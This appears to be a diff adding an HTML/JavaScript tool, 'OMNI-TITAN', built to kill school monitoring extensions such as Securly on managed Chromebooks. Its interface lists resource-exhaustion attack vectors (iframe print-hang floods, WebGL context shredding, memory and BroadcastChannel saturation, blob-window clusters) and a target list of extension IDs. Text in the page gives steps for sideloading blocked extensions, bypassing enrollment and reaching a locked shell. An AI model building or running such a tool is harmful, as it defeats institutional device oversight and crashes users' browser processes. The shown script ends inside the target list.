@@ -1,0 +1,823 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OMNI-TITAN :: SINGULARITY NEXUS V16[UNRESTRICTED]</title>
+    <style>
+        /* ==========================================================================
+           OMNI-TITAN CORE STYLESHEET (V16)
+           Advanced Glassmorphism, CSS Grid Architectures, & Procedural Textures
+           ========================================================================== */
+        :root {
+            --bg-base: #030305; --bg-panel: rgba(10, 10, 15, 0.85); --bg-card: #12121a;
+            --primary: #8a2be2; --primary-gl: rgba(138, 43, 226, 0.4); 
+            --accent: #00e5ff; --accent-gl: rgba(0, 229, 255, 0.3);
+            --danger: #ff0055; --danger-gl: rgba(255, 0, 85, 0.5);
+            --success: #00ff66; --warning: #ffaa00;
+            --text-h: #ffffff; --text-m: #d1d1e0; --text-d: #7a7a99;
+            --border: #2a2a3a; --border-hlt: #3f3f5a;
+            --font-ui: system-ui, -apple-system, sans-serif;
+            --font-mono: 'Courier New', Consolas, monospace;
+        }
+        
+        * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; outline: none; }
+        ::-webkit-scrollbar { width: 6px; height: 6px; }
+        ::-webkit-scrollbar-track { background: var(--bg-base); }
+        ::-webkit-scrollbar-thumb { background: var(--border-hlt); border-radius: 3px; }
+        ::-webkit-scrollbar-thumb:hover { background: var(--primary); }
+
+        /* Base64 Procedural CRT Noise Texture for Background */
+        body {
+            background-color: var(--bg-base);
+            background-image: url('data:image/svg+xml;base64,PHN2ZyB4bWxucz0naHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmcnIHdpZHRoPSc0JyBoZWlnaHQ9JzQnPgo8cmVjdCB3aWR0aD0nNCcgaGVpZ2h0PSc0JyBmaWxsPScjMDMwMzA1Jy8+CjxyZWN0IHdpZHRoPScxJyBoZWlnaHQ9JzEnIGZpbGw9JyMxMTEnLz4KPHJlY3QgeD0nMicgeT0nMicgd2lkdGg9JzEnIGhlaWdodD0nMScgZmlsbD0nIzExMScvPgo8L3N2Zz4=');
+            color: var(--text-m); font-family: var(--font-ui); height: 100vh; overflow: hidden;
+            display: grid; grid-template-columns: 300px 1fr; grid-template-rows: 1fr 220px;
+        }
+
+        /* --- SIDEBAR ARCHITECTURE --- */
+        aside {
+            grid-column: 1; grid-row: 1 / 3;
+            background: var(--bg-panel); backdrop-filter: blur(20px);
+            border-right: 1px solid var(--border);
+            display: flex; flex-direction: column; padding: 25px 20px; z-index: 50;
+            box-shadow: 5px 0 30px rgba(0,0,0,0.8);
+        }
+        .brand-zone { text-align: center; margin-bottom: 30px; position: relative; }
+        .brand-title { font-family: var(--font-mono); font-weight: 900; font-size: 28px; color: var(--text-h); text-transform: uppercase; letter-spacing: -1px; text-shadow: 0 0 20px var(--primary-gl); }
+        .brand-title span { color: var(--danger); text-shadow: 0 0 15px var(--danger-gl); }
+        .brand-sub { font-size: 10px; color: var(--accent); font-family: var(--font-mono); letter-spacing: 3px; margin-top: 5px; display: block; }
+        
+        .nav-menu { display: flex; flex-direction: column; gap: 10px; flex: 1; }
+        .nav-item {
+            padding: 14px 18px; border-radius: 8px; cursor: pointer; color: var(--text-d);
+            font-weight: 600; font-size: 13px; display: flex; align-items: center; gap: 14px;
+            transition: all 0.2s cubic-bezier(0.4, 0, 0.2, 1); border: 1px solid transparent;
+            background: rgba(255,255,255,0.02);
+        }
+        .nav-item svg { width: 18px; height: 18px; fill: currentColor; opacity: 0.7; }
+        .nav-item:hover { background: rgba(255,255,255,0.05); color: var(--text-h); transform: translateX(5px); }
+        .nav-item:hover svg { opacity: 1; }
+        .nav-item.active { 
+            background: linear-gradient(90deg, rgba(138,43,226,0.2) 0%, rgba(0,0,0,0) 100%);
+            color: var(--primary); border-left: 3px solid var(--primary);
+            box-shadow: inset 10px 0 20px -10px var(--primary-gl);
+            transform: translateX(5px);
+        }
+        .nav-item.active svg { fill: var(--primary); opacity: 1; filter: drop-shadow(0 0 5px var(--primary)); }
+
+        .sys-monitor { background: var(--bg-card); border: 1px solid var(--border); border-radius: 10px; padding: 18px; margin-top: auto; }
+        .sys-monitor h4 { font-size: 10px; color: var(--text-d); text-transform: uppercase; letter-spacing: 1px; margin-bottom: 12px; border-bottom: 1px solid var(--border); padding-bottom: 5px; }
+        .stat-row { display: flex; justify-content: space-between; margin-bottom: 10px; font-size: 11px; font-family: var(--font-mono); color: var(--text-m); }
+        .stat-row:last-child { margin-bottom: 0; }
+        .stat-v { color: var(--accent); font-weight: bold; text-shadow: 0 0 8px var(--accent-gl); }
+
+        /* --- MAIN VIEWPORT --- */
+        main {
+            grid-column: 2; grid-row: 1; overflow-y: auto; overflow-x: hidden; position: relative;
+            background: radial-gradient(circle at 100% 0%, rgba(138,43,226,0.08) 0%, transparent 60%);
+        }
+        .header-bar {
+            position: sticky; top: 0; background: rgba(3,3,5,0.85); backdrop-filter: blur(15px); -webkit-backdrop-filter: blur(15px);
+            padding: 20px 40px; border-bottom: 1px solid var(--border);
+            display: flex; justify-content: space-between; align-items: center; z-index: 40;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+        .header-bar h1 { font-size: 22px; font-weight: 800; color: var(--text-h); letter-spacing: -0.5px; display:flex; align-items:center; gap:10px; }
+        
+        .view-pane { padding: 40px; display: none; animation: slideIn 0.4s cubic-bezier(0.16, 1, 0.3, 1); }
+        .view-pane.active { display: block; }
+        @keyframes slideIn { from { opacity: 0; transform: translateY(20px) scale(0.98); } to { opacity: 1; transform: translateY(0) scale(1); } }
+
+        /* --- GRID & CARDS --- */
+        .card-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr)); gap: 24px; }
+        .card {
+            background: linear-gradient(145deg, var(--bg-card) 0%, #0d0d14 100%);
+            border: 1px solid var(--border); border-radius: 14px; padding: 22px;
+            position: relative; transition: all 0.25s ease; cursor: pointer; overflow: hidden;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.3);
+        }
+        .card::before { content: ''; position: absolute; left: 0; top: 0; width: 4px; height: 100%; background: var(--border-hlt); transition: 0.3s; }
+        .card:hover { transform: translateY(-4px); border-color: #555; box-shadow: 0 12px 25px rgba(0,0,0,0.5); }
+        .card.vuln::before { background: var(--success); box-shadow: 0 0 20px var(--success); }
+        .card.ghost { opacity: 0.5; filter: grayscale(1); }
+        .card.ghost:hover { opacity: 0.8; filter: grayscale(0.5); }
+        .card.dead::before { background: var(--danger); box-shadow: 0 0 20px var(--danger); }
+        .card.selected { border-color: var(--danger); background: rgba(255,0,85,0.05); transform: scale(1.02); }
+        .card.selected::before { background: var(--danger); width: 100%; opacity: 0.1; }
+
+        .c-head { display: flex; align-items: flex-start; gap: 16px; margin-bottom: 16px; }
+        .c-icon { width: 50px; height: 50px; border-radius: 10px; background: #000; border: 1px solid #333; padding: 8px; box-shadow: inset 0 0 10px rgba(255,255,255,0.05); }
+        .c-info { flex: 1; overflow: hidden; }
+        .c-title { font-weight: 800; font-size: 16px; color: var(--text-h); margin-bottom: 4px; white-space: nowrap; text-overflow: ellipsis; overflow: hidden; }
+        .c-id { font-family: var(--font-mono); font-size: 10px; color: var(--text-d); background: rgba(0,0,0,0.5); padding: 2px 6px; border-radius: 4px; display: inline-block; }
+        
+        .badge-row { display: flex; justify-content: space-between; align-items: center; margin-top: 15px; border-top: 1px dashed var(--border); padding-top: 15px; }
+        .badge { padding: 4px 10px; border-radius: 6px; font-size: 10px; font-weight: 800; font-family: var(--font-mono); text-transform: uppercase; letter-spacing: 1px; }
+        .b-vuln { background: rgba(0,255,102,0.1); color: var(--success); border: 1px solid rgba(0,255,102,0.3); }
+        .b-ghost { background: rgba(122,122,153,0.1); color: var(--text-d); border: 1px solid rgba(122,122,153,0.3); }
+        .b-dead { background: rgba(255,0,85,0.1); color: var(--danger); border: 1px solid rgba(255,0,85,0.5); box-shadow: 0 0 10px var(--danger-gl); animation: pulse 2s infinite; }
+        
+        .wd-tog { font-size: 10px; font-family: var(--font-mono); font-weight: bold; cursor: pointer; display: flex; align-items: center; gap: 5px; color: var(--text-d); transition: 0.2s; }
+        .wd-tog.on { color: var(--accent); text-shadow: 0 0 8px var(--accent-gl); }
+        .wd-tog:hover { filter: brightness(1.5); }
+        .wd-dot { width: 8px; height: 8px; border-radius: 50%; background: #333; transition: 0.2s; }
+        .wd-tog.on .wd-dot { background: var(--accent); box-shadow: 0 0 8px var(--accent); }
+
+        @keyframes pulse { 0% { opacity:1; } 50% { opacity:0.6; } 100% { opacity:1; } }
+
+        /* --- BUTTONS & CONTROLS --- */
+        .btn {
+            background: var(--bg-card); color: var(--text-h); border: 1px solid var(--border-hlt);
+            padding: 12px 20px; border-radius: 8px; cursor: pointer; font-weight: 600; font-size: 13px;
+            font-family: var(--font-ui); transition: all 0.2s cubic-bezier(0.4, 0, 0.2, 1);
+            display: inline-flex; align-items: center; justify-content: center; gap: 8px;
+        }
+        .btn svg { width: 16px; height: 16px; fill: currentColor; }
+        .btn:hover { background: #222230; border-color: #666; transform: translateY(-2px); box-shadow: 0 5px 15px rgba(0,0,0,0.3); }
+        .btn:active { transform: translateY(0); }
+        
+        .btn-pri { background: linear-gradient(135deg, var(--primary) 0%, #6a0dad 100%); color: white; border: none; box-shadow: 0 4px 20px var(--primary-gl); }
+        .btn-pri:hover { background: linear-gradient(135deg, #b070ff 0%, #8a2be2 100%); box-shadow: 0 6px 25px rgba(138,43,226,0.6); }
+        
+        .btn-dan { background: rgba(255,0,85,0.1); color: var(--danger); border-color: rgba(255,0,85,0.4); }
+        .btn-dan:hover { background: var(--danger); color: white; box-shadow: 0 4px 20px var(--danger-gl); }
+
+        .panel { background: rgba(18,18,26,0.5); backdrop-filter: blur(10px); border: 1px solid var(--border); border-radius: 12px; padding: 25px; margin-bottom: 25px; }
+        .panel h3 { color: var(--accent); font-size: 13px; font-family: var(--font-mono); text-transform: uppercase; letter-spacing: 2px; margin: 0 0 20px 0; display: flex; align-items: center; gap: 10px; border-bottom: 1px solid rgba(0,229,255,0.2); padding-bottom: 10px; }
+        .panel p { font-size: 13px; color: var(--text-m); line-height: 1.6; margin-bottom: 15px; }
+
+        /* Custom Toggle Switch */
+        .t-row { display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; padding: 12px 16px; background: rgba(0,0,0,0.4); border-radius: 8px; border: 1px solid #1a1a24; transition: 0.2s; }
+        .t-row:hover { border-color: #333; background: rgba(0,0,0,0.6); }
+        .t-info { display: flex; flex-direction: column; gap: 4px; }
+        .t-title { font-weight: 700; font-size: 13px; color: var(--text-h); }
+        .t-desc { font-size: 10px; color: var(--text-d); font-family: var(--font-mono); line-height: 1.4; max-width: 280px; }
+        
+        .switch { position: relative; display: inline-block; width: 46px; height: 24px; flex-shrink: 0; }
+        .switch input { opacity: 0; width: 0; height: 0; }
+        .slider { position: absolute; cursor: pointer; inset: 0; background-color: #222; transition: .3s cubic-bezier(0.4, 0, 0.2, 1); border-radius: 24px; border: 1px solid #444; }
+        .slider:before { position: absolute; content: ""; height: 16px; width: 16px; left: 3px; bottom: 3px; background-color: #aaa; transition: .3s cubic-bezier(0.4, 0, 0.2, 1); border-radius: 50%; box-shadow: 0 2px 5px rgba(0,0,0,0.5); }
+        input:checked + .slider { background-color: var(--primary); border-color: #b070ff; }
+        input:checked + .slider:before { transform: translateX(22px); background-color: #fff; box-shadow: 0 0 10px #fff; }
+
+        /* Range Slider */
+        .range-wrap { margin: 20px 0; background: rgba(0,0,0,0.3); padding: 20px; border-radius: 8px; border: 1px solid #222; }
+        .range-head { display: flex; justify-content: space-between; align-items: center; margin-bottom: 15px; }
+        .r-title { font-weight: 700; font-size: 14px; }
+        .r-val { font-family: var(--font-mono); color: var(--danger); font-weight: 900; font-size: 18px; text-shadow: 0 0 10px var(--danger-gl); }
+        input[type=range] { width: 100%; -webkit-appearance: none; background: transparent; }
+        input[type=range]:focus { outline: none; }
+        input[type=range]::-webkit-slider-thumb { -webkit-appearance: none; height: 24px; width: 24px; border-radius: 50%; background: var(--danger); cursor: pointer; box-shadow: 0 0 15px var(--danger-gl), inset 0 0 5px rgba(255,255,255,0.5); margin-top: -10px; border: 2px solid #fff; transition: 0.2s; }
+        input[type=range]::-webkit-slider-thumb:hover { transform: scale(1.2); }
+        input[type=range]::-webkit-slider-runnable-track { width: 100%; height: 6px; cursor: pointer; background: #333; border-radius: 3px; box-shadow: inset 0 1px 3px rgba(0,0,0,0.5); }
+
+        /* Inputs */
+        .inp-txt { background: #0a0a0f; border: 1px solid #333; color: white; padding: 14px; border-radius: 8px; font-family: var(--font-mono); font-size: 12px; transition: 0.2s; width: 100%; }
+        .inp-txt:focus { border-color: var(--primary); box-shadow: 0 0 10px var(--primary-gl); outline: none; }
+
+        /* --- ACTION BAR (Floating) --- */
+        .action-bar {
+            position: fixed; bottom: 230px; right: 40px;
+            background: rgba(15,15,20,0.95); backdrop-filter: blur(20px); -webkit-backdrop-filter: blur(20px);
+            border: 1px solid var(--danger); padding: 18px 25px; border-radius: 16px;
+            display: flex; align-items: center; gap: 30px; z-index: 100;
+            box-shadow: 0 20px 50px rgba(0,0,0,0.8), 0 0 40px var(--danger-gl);
+            transform: translateY(150%); transition: transform 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+        .action-bar.show { transform: translateY(0); }
+        .ab-info { display: flex; flex-direction: column; gap: 4px; }
+        .ab-count { font-weight: 900; font-size: 20px; color: white; display:flex; align-items:center; gap:10px; }
+        .ab-count::before { content:''; display:block; width:10px; height:10px; background:var(--danger); border-radius:50%; animation:pulse 1s infinite; }
+        .ab-sub { font-size: 10px; color: var(--danger); font-family: var(--font-mono); text-transform: uppercase; letter-spacing: 2px; }
+        
+        .nuke-btn {
+            background: linear-gradient(45deg, #ff0055 0%, #aa0000 100%); color: white; border: 1px solid #ff4d88;
+            padding: 16px 36px; border-radius: 8px; font-weight: 900; font-family: var(--font-mono); font-size: 18px;
+            letter-spacing: 2px; cursor: pointer; text-shadow: 0 2px 4px rgba(0,0,0,0.5);
+            box-shadow: 0 0 30px rgba(255,0,85,0.6), inset 0 2px 5px rgba(255,255,255,0.3);
+            transition: all 0.2s; text-transform: uppercase; display: flex; align-items: center; gap: 10px;
+        }
+        .nuke-btn svg { width: 24px; height: 24px; fill: currentColor; }
+        .nuke-btn:hover { background: linear-gradient(45deg, #ff3377 0%, #ff0055 100%); transform: scale(1.05) translateY(-2px); box-shadow: 0 10px 40px rgba(255,0,85,0.8); }
+        .nuke-btn:active { transform: scale(0.95); }
+
+        /* --- TERMINAL LOGGER --- */
+        .term-wrap {
+            grid-column: 2; grid-row: 2; background: #030305; border-top: 1px solid var(--border-hlt);
+            position: relative; display: flex; flex-direction: column; overflow: hidden;
+        }
+        .term-head { background: #0a0a0f; padding: 6px 15px; border-bottom: 1px solid #222; display: flex; justify-content: space-between; align-items: center; font-family: var(--font-mono); font-size: 10px; color: #666; }
+        .term-body { padding: 15px 20px; overflow-y: auto; font-family: var(--font-mono); font-size: 12px; line-height: 1.6; flex: 1; scroll-behavior: smooth; }
+        .log-line { margin-bottom: 4px; word-break: break-all; display: flex; gap: 10px; align-items: flex-start; animation: fadeInLog 0.2s ease; }
+        @keyframes fadeInLog { from { opacity:0; transform:translateX(-10px); } to { opacity:1; transform:translateX(0); } }
+        .l-time { color: #555; white-space: nowrap; }
+        .l-tag { padding: 0 4px; border-radius: 2px; font-weight: bold; white-space: nowrap; }
+        .t-sys { background: #222; color: #aaa; } .t-ok { background: rgba(0,255,102,0.2); color: var(--success); }
+        .t-wrn { background: rgba(255,170,0,0.2); color: var(--warning); } .t-err { background: rgba(255,0,85,0.2); color: var(--danger); box-shadow: 0 0 10px var(--danger-gl); }
+        .l-msg { color: #ccc; }
+        .l-msg.m-err { color: #ff6688; } .l-msg.m-ok { color: #88ffaa; } .l-msg.m-wrn { color: #ffcc66; }
+
+        /* Service Worker Radar */
+        .sw-box { border: 1px solid #333; border-radius: 8px; background: #050508; overflow: hidden; }
+        .sw-list { max-height: 180px; overflow-y: auto; padding: 10px; }
+        .sw-item { display: flex; justify-content: space-between; align-items: center; padding: 8px 12px; border-bottom: 1px dashed #222; font-family: var(--font-mono); font-size: 11px; color: #999; transition: 0.2s; }
+        .sw-item:hover { background: rgba(255,255,255,0.03); color: #fff; }
+        .sw-scope { overflow: hidden; text-overflow: ellipsis; white-space: nowrap; max-width: 70%; }
+        .sw-kill { background: rgba(255,0,85,0.1); border: 1px solid rgba(255,0,85,0.3); color: var(--danger); padding: 4px 10px; border-radius: 4px; cursor: pointer; font-weight: bold; transition: 0.2s; }
+        .sw-kill:hover { background: var(--danger); color: #fff; box-shadow: 0 0 10px var(--danger-gl); }
+
+    </style>
+</head>
+<body>
+
+    <!-- SVG Definitions for Inline Use -->
+    <svg style="display:none;">
+        <symbol id="ic-dash" viewBox="0 0 24 24"><rect x="3" y="3" width="7" height="7"></rect><rect x="14" y="3" width="7" height="7"></rect><rect x="14" y="14" width="7" height="7"></rect><rect x="3" y="14" width="7" height="7"></rect></symbol>
+        <symbol id="ic-radar" viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path><circle cx="12" cy="12" r="3"></circle></symbol>
+        <symbol id="ic-matrix" viewBox="0 0 24 24"><polyline points="16 18 22 12 16 6"></polyline><polyline points="8 6 2 12 8 18"></polyline></symbol>
+        <symbol id="ic-tools" viewBox="0 0 24 24"><path d="M14.7 6.3a1 1 0 0 0 0 1.4l1.6 1.6a1 1 0 0 0 1.4 0l3.77-3.77a6 6 0 0 1-7.94 7.94l-6.91 6.91a2.12 2.12 0 0 1-3-3l6.91-6.91a6 6 0 0 1 7.94-7.94l-3.76 3.76z"></path></symbol>
+        <symbol id="ic-scan" viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"></circle><line x1="21" y1="21" x2="16.65" y2="16.65"></line></symbol>
+        <symbol id="ic-sel" viewBox="0 0 24 24"><path d="M22 11.08V12a10 10 0 1 1-5.93-9.14"></path><polyline points="22 4 12 14.01 9 11.01"></polyline></symbol>
+        <symbol id="ic-ext" viewBox="0 0 24 24"><path d="M12 2v20M17 5H9.5a3.5 3.5 0 0 0 0 7h5a3.5 3.5 0 0 1 0 7H6"></path></symbol>
+        <symbol id="ic-skull" viewBox="0 0 24 24"><path d="M12 2C7.58 2 4 5.58 4 10v4h2v6h2v-2h2v2h2v-2h2v2h2v-6h2v-4c0-4.42-3.58-8-8-8zm-2 9c-.83 0-1.5-.67-1.5-1.5S9.17 8 10 8s1.5.67 1.5 1.5S10.83 11 10 11zm4 0c-.83 0-1.5-.67-1.5-1.5S13.17 8 14 8s1.5.67 1.5 1.5S14.83 11 14 11z"></path></symbol>
+    </svg>
+
+    <aside>
+        <div class="brand-zone">
+            <div class="brand-title">OMNI<span>TITAN</span></div>
+            <div class="brand-sub">SINGULARITY NEXUS V16</div>
+        </div>
+
+        <div class="nav-menu">
+            <div class="nav-item active" onclick="OMNI.UI.tab('v-dash', this)"><svg><use href="#ic-dash"></use></svg>Target Dashboard</div>
+            <div class="nav-item" onclick="OMNI.UI.tab('v-rad', this)"><svg><use href="#ic-radar"></use></svg>Radar & Registry</div>
+            <div class="nav-item" onclick="OMNI.UI.tab('v-mat', this)"><svg><use href="#ic-matrix"></use></svg>Exploit Matrix</div>
+            <div class="nav-item" onclick="OMNI.UI.tab('v-tls', this)"><svg><use href="#ic-tools"></use></svg>System Overrides</div>
+        </div>
+
+        <div class="sys-monitor">
+            <h4>Kernel Diagnostics</h4>
+            <div class="stat-row"><span>LogCores:</span><span class="stat-v" id="st-core">--</span></div>
+            <div class="stat-row"><span>Memory:</span><span class="stat-v" id="st-mem">--</span></div>
+            <div class="stat-row"><span>Engine:</span><span class="stat-v" style="color:var(--success)">V16 STABLE</span></div>
+            <div class="stat-row" style="margin-top:8px; padding-top:8px; border-top:1px dashed #333;">
+                <span>C2 Hive:</span><span class="stat-v" id="st-hive" style="color:var(--warning)">INIT...</span>
+            </div>
+        </div>
+    </aside>
+
+    <main>
+        <header class="header-bar">
+            <h1 id="page-title">Active Surveillance Threats</h1>
+            <div style="display: flex; gap: 15px;">
+                <button class="btn" id="btn-sel" onclick="OMNI.SYSTEM.toggleMode()">
+                    <svg><use href="#ic-sel"></use></svg> Target Lock Mode
+                </button>
+                <button class="btn btn-pri" onclick="OMNI.SYSTEM.scan()">
+                    <svg><use href="#ic-scan"></use></svg> Deep Radar Sweep
+                </button>
+            </div>
+        </header>
+
+        <!-- DASHBOARD -->
+        <div id="v-dash" class="view-pane active">
+            <div class="panel" style="border-color: var(--danger); background: rgba(255,0,85,0.05);">
+                <h3><svg style="width:20px;height:20px;fill:var(--danger);"><use href="#ic-skull"></use></svg> CRITICAL OVERRIDE ACTIVE</h3>
+                <p style="color: #ffb3c6; margin:0;">ChromeOS v129+ utilizes Strict Site Isolation and ServiceWorker persistence. Standard iframe flooding is mitigated. The <b>SINGULARITY</b> protocol implements Cross-Origin Contamination (SharedWorker C2 + BroadcastChannel Memory Saturation) to force OS-level Kernel starvation and guarantee process elimination.</p>
+            </div>
+            <div id="grid-active" class="card-grid"></div>
+        </div>
+
+        <!-- RADAR & REGISTRY -->
+        <div id="v-rad" class="view-pane">
+            <div class="panel">
+                <h3><svg style="width:18px;height:18px;fill:var(--accent);"><use href="#ic-ext"></use></svg> Manual Entity Injection</h3>
+                <p>Inject unlisted extension definitions into the execution database. Requires internal ID.</p>
+                <div style="display: flex; gap: 15px;">
+                    <input type="text" id="c-name" class="inp-txt" placeholder="Alias (e.g. TestBlocker)" style="flex:1;">
+                    <input type="text" id="c-url" class="inp-txt" placeholder="chrome-extension://[ID]/[manifest_path]" style="flex:2;">
+                    <button class="btn btn-pri" style="box-shadow:none;" onclick="OMNI.UI.addCust()">Inject</button>
+                </div>
+            </div>
+
+            <div class="panel">
+                <h3>ServiceWorker Radar</h3>
+                <p>Manifest V3 extensions rely on hidden background workers. Purging these severs C2 persistence.</p>
+                <div class="sw-box">
+                    <div id="sw-list" class="sw-list">Awaiting Sweep...</div>
+                    <div style="background:#111; border-top:1px solid #333; padding:10px;">
+                        <button class="btn" style="width:100%; border-color:#444;" onclick="OMNI.SYSTEM.scanSW()">Sweep Worker Registry</button>
+                    </div>
+                </div>
+            </div>
+            
+            <h3 style="margin: 30px 0 15px; color:var(--text-h); border-bottom:1px solid var(--border); padding-bottom:10px;">Complete Target Database</h3>
+            <div id="grid-all" class="card-grid"></div>
+        </div>
+
+        <!-- EXPLOIT MATRIX -->
+        <div id="v-mat" class="view-pane">
+            <div class="card-grid" style="grid-template-columns: 1fr 1fr;">
+                <div class="panel" style="margin:0;">
+                    <h3>Primary Vectors (GPU/Render)</h3>
+                    <div class="t-row"><div class="t-info"><span class="t-title">I-Spool Deadlock</span><span class="t-desc">Classic Print Hang deadlock via Iframe flood.</span></div><label class="switch"><input type="checkbox" id="v-prt" checked><span class="slider"></span></label></div>
+                    <div class="t-row"><div class="t-info"><span class="t-title">GPU Context Shredder</span><span class="t-desc">WebGl buffer flood + context loss loop.</span></div><label class="switch"><input type="checkbox" id="v-gpu" checked><span class="slider"></span></label></div>
+                    <div class="t-row"><div class="t-info"><span class="t-title">Houdini Paint Lock</span><span class="t-desc">Infinite while() loop on CSS paint thread.</span></div><label class="switch"><input type="checkbox" id="v-css" checked><span class="slider"></span></label></div>
+                    <div class="t-row"><div class="t-info"><span class="t-title">DOM Flashbang</span><span class="t-desc">Forces constant layout thrashing/recalc.</span></div><label class="switch"><input type="checkbox" id="v-dom"><span class="slider"></span></label></div>
+                </div>
+                <div class="panel" style="margin:0;">
+                    <h3>Secondary Vectors (CPU/Mem/IO)</h3>
+                    <div class="t-row"><div class="t-info"><span class="t-title">ArrayBuffer Flood</span><span class="t-desc">Massive RAM allocations targeting OOM.</span></div><label class="switch"><input type="checkbox" id="v-ram" checked><span class="slider"></span></label></div>
+                    <div class="t-row"><div class="t-info"><span class="t-title">WASM Logic Bomb</span><span class="t-desc">Rapidly compiles corrupt WebAssembly.</span></div><label class="switch"><input type="checkbox" id="v-wsm" checked><span class="slider"></span></label></div>
+                    <div class="t-row"><div class="t-info"><span class="t-title">IPC Channel Flood</span><span class="t-desc">Jams Chrome's internal MessagePorts.</span></div><label class="switch"><input type="checkbox" id="v-ipc" checked><span class="slider"></span></label></div>
+                    <div class="t-row"><div class="t-info"><span class="t-title">IndexedDB Quota Hog</span><span class="t-desc">Fills local disk space causing write errors.</span></div><label class="switch"><input type="checkbox" id="v-idx" checked><span class="slider"></span></label></div>
+                </div>
+            </div>
+
+            <div class="panel" style="margin-top: 24px; border-color: var(--primary);">
+                <h3>Cross-Origin Delivery (V129+ Bypass)</h3>
+                <p>Standard popups are isolated. We utilize Null-Origin Blob URLs and a Shared BroadcastChannel C2 to saturate memory across Chrome's process boundaries, crashing the service workers.</p>
+                <div class="t-row" style="background:rgba(138,43,226,0.1); border-color:var(--primary-gl);">
+                    <div class="t-info"><span class="t-title" style="color:var(--text-h)">BroadcastChannel Saturation</span><span class="t-desc" style="color:var(--text-m)">Spams 5MB payloads across tabs to murder background processes.</span></div>
+                    <label class="switch"><input type="checkbox" id="v-bca" checked><span class="slider"></span></label>
+                </div>
+                <div class="t-row" style="background:rgba(0,229,255,0.1); border-color:var(--accent-gl);">
+                    <div class="t-info"><span class="t-title" style="color:var(--text-h)">Multi-Cluster Null-Origin Payload</span><span class="t-desc" style="color:var(--text-m)">Deploys 4x separate blob: windows to spread the CPU load.</span></div>
+                    <label class="switch"><input type="checkbox" id="v-clu" checked><span class="slider"></span></label>
+                </div>
+
+                <div class="range-wrap">
+                    <div class="range-head">
+                        <span class="r-title">IFrame Parasite Injection Max</span>
+                        <span class="r-val" id="r-val">5000</span>
+                    </div>
+                    <input type="range" min="1000" max="25000" step="500" value="5000" id="r-inp" oninput="document.getElementById('r-val').innerText = this.value">
+                    <div style="font-size:11px; color:var(--warning); margin-top:10px;"><b>WARNING:</b> Exceeding Hardware Optimal Cap may cause full OS Kernel Panic instead of targeted process death.</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- OVERRIDES -->
+        <div id="v-tls" class="view-pane">
+            <div class="card-grid" style="grid-template-columns: 1fr 1fr;">
+                <div class="panel" style="margin:0;">
+                    <h3>System Shortcut APIs</h3>
+                    <p>Execute direct URI jumps. Access depends on Admin Policy rigor.</p>
+                    <div style="display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-top: 20px;">
+                        <button class="btn" onclick="OMNI.TOOLS.jmp('chrome://flags')">chrome://flags</button>
+                        <button class="btn" onclick="OMNI.TOOLS.jmp('chrome://extensions')">chrome://extensions</button>
+                        <button class="btn" onclick="OMNI.TOOLS.jmp('chrome://policy')">chrome://policy</button>
+                        <button class="btn" onclick="OMNI.TOOLS.jmp('chrome://network')">chrome://network</button>
+                        <button class="btn" onclick="OMNI.TOOLS.jmp('chrome://device-log')">Device Logs</button>
+                        <button class="btn" onclick="OMNI.TOOLS.jmp('chrome://os-settings/crostini')">Linux (Beta)</button>
+                        <button class="btn" onclick="OMNI.TOOLS.jmp('chrome://management')">Management</button>
+                        <button class="btn btn-dan" onclick="OMNI.TOOLS.nukeSW()">KILL ALL SWs</button>
+                    </div>
+                </div>
+                 <div class="panel" style="margin:0;">
+                    <h3>Tactical De-provisioning</h3>
+                    <p style="margin-bottom:10px;"><b>Crosh Shell:</b> <code>Ctrl + Alt + T</code>. If locked, executing <code>chrome://network</code> concurrently exploits priority handling to bypass.</p>
+                    <p style="margin-bottom:10px;"><b>CRX Sideloading:</b> If dev mode is enabled via flags, download restricted extensions as <code>.crx</code> via external crawlers, convert to <code>.zip</code>, unpack, and 'Load Unpacked' to bypass ID inspection blocklists.</p>
+                    <p style="margin-bottom:15px;"><b>Physical Wipe (Powerwash):</b><br>1. Restart -> <code>Esc + Refresh + Power</code> -> <code>Ctrl+D</code>.<br>2. On Enterprise Enrollment: <code>Ctrl + Alt + E</code> overrides setup wizards (patched pre-2023).</p>
+                    <button class="btn btn-dan" style="width: 100%; border: 1px solid var(--danger);" onclick="alert('WARNING: Tampering with enrollment via hardware methods (battery pull, WP screw removal) violates TOS and can permanently brick the device. Proceed at own risk.')">Hardware Unenrollment Risk</button>
+                </div>
+            </div>
+        </div>
+        <div style="height: 150px;"></div>
+    </main>
+
+    <!-- SYSTEM TERMINAL -->
+    <div class="term-wrap">
+        <div class="term-head"><span>KERNEL IO LOG</span><span>V16.0</span></div>
+        <div class="term-body" id="term-out"></div>
+    </div>
+
+    <!-- ACTION BAR -->
+    <div class="action-bar" id="action-bar">
+        <div class="ab-info">
+            <span class="ab-count" id="ab-count">0 TARGETS LOCKED</span>
+            <span class="ab-sub">Awaiting Execution Command</span>
+        </div>
+        <button class="nuke-btn" onclick="OMNI.SYSTEM.fireSingularity()">
+            <svg><use href="#ic-skull"></use></svg> INITIATE SINGULARITY
+        </button>
+    </div>
+
+<script>
+/**
+ * ============================================================================
+ * OMNI-TITAN ENGINE V16[UNRESTRICTED]
+ * Full JS Logic: Databases, Heuristics, C2 Protocols, & Payload Generators
+ * ============================================================================
+ */
+(function() {
+    'use strict';
+
+    // --- MEGA DATABASE (45+ Curated Targets) ---
+    const DB_TARGETS = {
+        "Securly (New)": "chrome-extension://iheobagjkfklnlikgihanlhcddjoihkg/fonts/Metropolis.css",
+        "Securly (Alt 1)": "chrome-extension://joflmkccibkooplaeoinecjbmdebglab/fonts/Metropolis.css",
+        "Securly (Alt 2)": "chrome-extension://ckecmkbnoanpgplccmnoikfmpcdladkc/fonts/Metropolis.css",
